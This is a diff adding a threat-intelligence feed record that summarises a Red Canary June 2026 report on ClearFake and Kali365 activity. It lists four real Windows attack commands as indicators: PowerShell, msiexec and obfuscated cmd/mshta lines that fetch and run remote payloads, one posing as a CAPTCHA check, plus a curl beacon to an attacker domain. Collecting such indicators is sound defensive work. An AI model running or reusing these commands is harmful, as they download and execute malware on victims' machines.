@@ -1,0 +1,42 @@
+{
+ "id": "2026-06-18-red-canary-intelligence-insights-june-2026",
+ "source": "red-canary",
+ "sourceName": "Red Canary",
+ "title": "Intelligence Insights: June 2026",
+ "url": "https://redcanary.com/blog/threat-intelligence/intelligence-insights-june-2026/",
+ "published": "2026-06-18",
+ "summary": "ClearFake is the clear-cut number one again and Kali365 debuts in this month’s edition of Intelligence Insights",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl -fsS -4 --connect-timeout 5 --max-time 10 -X POST -H user: Qm7AzR1xBy9KpLs4DvTM_8Hc6Nj-G2fUe3Wo5YtXaI -H BuildID: b4n7QxHoDVLmTY9kEZjAr2Fcuw8zgpivl3Xy-s6tRN https://amber-22.com/api/metrics/run?event=pasted",
+   "program": "curl.exe",
+   "section": "Highlights from May"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "'PowerShell.exe' 'Write-Host(&{iex(irm(('ccud'+'mcx')+('.x'+'yz/u')))})2>$null' # Security check ✔️ I'm not a robot Verification ID: 138105",
+   "program": "powershell.exe",
+   "section": "Highlights from May"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "'C:\\WINDOWS\\system32\\msIeXec.exe' -PAcKᵃGE http://195.10.205.212/Cpcha /Q",
+   "program": "msiexec.exe",
+   "section": "Highlights from May"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "'cmd.exe' /c s^t^a^r^t '' /min C:\\windows\\system32\\cmd.exe /c '(for /f 'delims=' %E in ('echo C:\\Users\\username\\AppData\\Local\\Voter.pdf') do ^c^u^r^l^ -skLo '%E' 35613analytics.com/uuu && ^m^s^h^t^a^ '%E')'",
+   "program": "cmd.exe",
+   "section": "Highlights from May"
+  }
+ ]
+}
